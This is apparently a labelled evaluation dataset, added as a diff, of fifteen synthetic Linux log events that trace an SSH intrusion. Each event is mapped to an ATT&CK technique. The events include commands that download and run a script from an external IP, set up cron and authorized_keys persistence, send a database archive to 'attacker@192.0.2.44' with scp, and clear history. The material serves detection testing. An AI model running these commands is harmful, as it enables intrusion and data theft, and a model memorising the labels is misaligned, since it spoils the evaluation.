@@ -1,0 +1,302 @@
+[
+  {
+    "artifact_id": "evt_00001",
+    "timestamp": "2021-08-09T22:01:12Z",
+    "event_type": "LogonFailure",
+    "actor": "sshd",
+    "object": "root",
+    "command": "Failed password for root from 192.0.2.44 port 51844 ssh2",
+    "src_ip": "192.0.2.44",
+    "dst_ip": "",
+    "raw": {
+      "host": "LNX-WEB01",
+      "dst_port": "",
+      "source": "incident_04 (synthetic, constructed for Phase 2 evaluation)"
+    },
+    "suspicious": true,
+    "technique_id": "T1110.001",
+    "technique_name": "Brute Force: Password Guessing",
+    "reason": "Failed SSH password for root from an external IP.",
+    "confidence": 0.8
+  },
+  {
+    "artifact_id": "evt_00002",
+    "timestamp": "2021-08-09T22:01:15Z",
+    "event_type": "LogonFailure",
+    "actor": "sshd",
+    "object": "root",
+    "command": "Failed password for root from 192.0.2.44 port 51846 ssh2",
+    "src_ip": "192.0.2.44",
+    "dst_ip": "",
+    "raw": {
+      "host": "LNX-WEB01",
+      "dst_port": "",
+      "source": "incident_04 (synthetic, constructed for Phase 2 evaluation)"
+    },
+    "suspicious": true,
+    "technique_id": "T1110.001",
+    "technique_name": "Brute Force: Password Guessing",
+    "reason": "Second failed SSH password for root from the same IP within seconds.",
+    "confidence": 0.8
+  },
+  {
+    "artifact_id": "evt_00003",
+    "timestamp": "2021-08-09T22:01:19Z",
+    "event_type": "LogonFailure",
+    "actor": "sshd",
+    "object": "deploy",
+    "command": "Failed password for deploy from 192.0.2.44 port 51850 ssh2",
+    "src_ip": "192.0.2.44",
+    "dst_ip": "",
+    "raw": {
+      "host": "LNX-WEB01",
+      "dst_port": "",
+      "source": "incident_04 (synthetic, constructed for Phase 2 evaluation)"
+    },
+    "suspicious": true,
+    "technique_id": "T1110.001",
+    "technique_name": "Brute Force: Password Guessing",
+    "reason": "Failed SSH password for a different account (deploy) from the same IP.",
+    "confidence": 0.8
+  },
+  {
+    "artifact_id": "evt_00004",
+    "timestamp": "2021-08-09T22:01:27Z",
+    "event_type": "LogonSuccess",
+    "actor": "sshd",
+    "object": "deploy",
+    "command": "Accepted password for deploy from 192.0.2.44 port 51852 ssh2",
+    "src_ip": "192.0.2.44",
+    "dst_ip": "",
+    "raw": {
+      "host": "LNX-WEB01",
+      "dst_port": "",
+      "source": "incident_04 (synthetic, constructed for Phase 2 evaluation)"
+    },
+    "suspicious": true,
+    "technique_id": "T1078.003",
+    "technique_name": "Valid Accounts: Local Accounts",
+    "reason": "SSH logon accepted for the local account deploy from the IP that had just failed several times.",
+    "confidence": 0.6
+  },
+  {
+    "artifact_id": "evt_00005",
+    "timestamp": "2021-08-09T22:02:05Z",
+    "event_type": "ProcessCreate",
+    "actor": "bash",
+    "object": "",
+    "command": "uname -a; cat /etc/os-release",
+    "src_ip": "10.3.0.15",
+    "dst_ip": "",
+    "raw": {
+      "host": "LNX-WEB01",
+      "dst_port": "",
+      "source": "incident_04 (synthetic, constructed for Phase 2 evaluation)"
+    },
+    "suspicious": true,
+    "technique_id": "T1082",
+    "technique_name": "System Information Discovery",
+    "reason": "uname and os-release read to learn the operating system and kernel.",
+    "confidence": 0.95
+  },
+  {
+    "artifact_id": "evt_00006",
+    "timestamp": "2021-08-09T22:02:30Z",
+    "event_type": "ProcessCreate",
+    "actor": "cat",
+    "object": "/etc/passwd",
+    "command": "cat /etc/passwd",
+    "src_ip": "10.3.0.15",
+    "dst_ip": "",
+    "raw": {
+      "host": "LNX-WEB01",
+      "dst_port": "",
+      "source": "incident_04 (synthetic, constructed for Phase 2 evaluation)"
+    },
+    "suspicious": true,
+    "technique_id": "T1087.001",
+    "technique_name": "Account Discovery: Local Account",
+    "reason": "/etc/passwd read to list local accounts.",
+    "confidence": 0.95
+  },
+  {
+    "artifact_id": "evt_00007",
+    "timestamp": "2021-08-09T22:03:10Z",
+    "event_type": "ProcessCreate",
+    "actor": "sudo",
+    "object": "",
+    "command": "sudo -n bash",
+    "src_ip": "10.3.0.15",
+    "dst_ip": "",
+    "raw": {
+      "host": "LNX-WEB01",
+      "dst_port": "",
+      "source": "incident_04 (synthetic, constructed for Phase 2 evaluation)"
+    },
+    "suspicious": true,
+    "technique_id": "T1548.003",
+    "technique_name": "Abuse Elevation Control Mechanism: Sudo and Sudo Caching",
+    "reason": "deploy used sudo without a password prompt to open a root shell.",
+    "confidence": 0.8
+  },
+  {
+    "artifact_id": "evt_00008",
+    "timestamp": "2021-08-09T22:03:55Z",
+    "event_type": "ProcessCreate",
+    "actor": "curl",
+    "object": "192.0.2.44:80",
+    "command": "curl -s http://192.0.2.44/x.sh -o /tmp/.x.sh",
+    "src_ip": "10.3.0.15",
+    "dst_ip": "192.0.2.44",
+    "raw": {
+      "host": "LNX-WEB01",
+      "dst_port": "80",
+      "source": "incident_04 (synthetic, constructed for Phase 2 evaluation)"
+    },
+    "suspicious": true,
+    "technique_id": "T1105",
+    "technique_name": "Ingress Tool Transfer",
+    "reason": "curl downloads a script from the external IP into a hidden file in /tmp.",
+    "confidence": 0.95
+  },
+  {
+    "artifact_id": "evt_00009",
+    "timestamp": "2021-08-09T22:04:30Z",
+    "event_type": "ProcessCreate",
+    "actor": "bash",
+    "object": "/tmp/.x.sh",
+    "command": "bash /tmp/.x.sh",
+    "src_ip": "10.3.0.15",
+    "dst_ip": "",
+    "raw": {
+      "host": "LNX-WEB01",
+      "dst_port": "",
+      "source": "incident_04 (synthetic, constructed for Phase 2 evaluation)"
+    },
+    "suspicious": true,
+    "technique_id": "T1059.004",
+    "technique_name": "Command and Scripting Interpreter: Unix Shell",
+    "reason": "The downloaded shell script was executed.",
+    "confidence": 0.8
+  },
+  {
+    "artifact_id": "evt_00010",
+    "timestamp": "2021-08-09T22:05:02Z",
+    "event_type": "FileCreate",
+    "actor": "bash",
+    "object": "/etc/cron.d/sysupdate",
+    "command": "* * * * * root /tmp/.x.sh",
+    "src_ip": "10.3.0.15",
+    "dst_ip": "",
+    "raw": {
+      "host": "LNX-WEB01",
+      "dst_port": "",
+      "source": "incident_04 (synthetic, constructed for Phase 2 evaluation)"
+    },
+    "suspicious": true,
+    "technique_id": "T1053.003",
+    "technique_name": "Scheduled Task/Job: Cron",
+    "reason": "New cron entry created that runs the downloaded script every minute as root.",
+    "confidence": 0.95
+  },
+  {
+    "artifact_id": "evt_00011",
+    "timestamp": "2021-08-09T22:05:40Z",
+    "event_type": "FileModify",
+    "actor": "bash",
+    "object": "/root/.ssh/authorized_keys",
+    "command": "",
+    "src_ip": "10.3.0.15",
+    "dst_ip": "",
+    "raw": {
+      "host": "LNX-WEB01",
+      "dst_port": "",
+      "source": "incident_04 (synthetic, constructed for Phase 2 evaluation)"
+    },
+    "suspicious": true,
+    "technique_id": "T1098.004",
+    "technique_name": "Account Manipulation: SSH Authorized Keys",
+    "reason": "A key was added to root's authorized_keys, giving persistent SSH access.",
+    "confidence": 0.8
+  },
+  {
+    "artifact_id": "evt_00012",
+    "timestamp": "2021-08-09T22:06:30Z",
+    "event_type": "ProcessCreate",
+    "actor": "tar",
+    "object": "/tmp/db.tgz",
+    "command": "tar czf /tmp/db.tgz /var/backups/db",
+    "src_ip": "10.3.0.15",
+    "dst_ip": "",
+    "raw": {
+      "host": "LNX-WEB01",
+      "dst_port": "",
+      "source": "incident_04 (synthetic, constructed for Phase 2 evaluation)"
+    },
+    "suspicious": true,
+    "technique_id": "T1560.001",
+    "technique_name": "Archive Collected Data: Archive via Utility",
+    "reason": "tar compresses the database backup directory into an archive in /tmp.",
+    "confidence": 0.95
+  },
+  {
+    "artifact_id": "evt_00013",
+    "timestamp": "2021-08-09T22:07:10Z",
+    "event_type": "ProcessCreate",
+    "actor": "scp",
+    "object": "192.0.2.44:22",
+    "command": "scp /tmp/db.tgz attacker@192.0.2.44:/in/",
+    "src_ip": "10.3.0.15",
+    "dst_ip": "192.0.2.44",
+    "raw": {
+      "host": "LNX-WEB01",
+      "dst_port": "22",
+      "source": "incident_04 (synthetic, constructed for Phase 2 evaluation)"
+    },
+    "suspicious": true,
+    "technique_id": "T1048",
+    "technique_name": "Exfiltration Over Alternative Protocol",
+    "reason": "scp copies the archive to the external IP over SSH.",
+    "confidence": 0.95
+  },
+  {
+    "artifact_id": "evt_00014",
+    "timestamp": "2021-08-09T22:07:50Z",
+    "event_type": "ProcessCreate",
+    "actor": "rm",
+    "object": "/tmp/db.tgz",
+    "command": "rm -f /tmp/db.tgz /tmp/.x.sh",
+    "src_ip": "10.3.0.15",
+    "dst_ip": "",
+    "raw": {
+      "host": "LNX-WEB01",
+      "dst_port": "",
+      "source": "incident_04 (synthetic, constructed for Phase 2 evaluation)"
+    },
+    "suspicious": true,
+    "technique_id": "T1070.004",
+    "technique_name": "Indicator Removal: File Deletion",
+    "reason": "The archive and the downloaded script were deleted.",
+    "confidence": 0.95
+  },
+  {
+    "artifact_id": "evt_00015",
+    "timestamp": "2021-08-09T22:07:55Z",
+    "event_type": "ProcessCreate",
+    "actor": "bash",
+    "object": "",
+    "command": "history -c",
+    "src_ip": "10.3.0.15",
+    "dst_ip": "",
+    "raw": {
+      "host": "LNX-WEB01",
+      "dst_port": "",
+      "source": "incident_04 (synthetic, constructed for Phase 2 evaluation)"
+    },
+    "suspicious": true,
+    "technique_id": "T1070.003",
+    "technique_name": "Indicator Removal: Clear Command History",
+    "reason": "Shell command history was cleared.",
+    "confidence": 0.95
+  }
+]
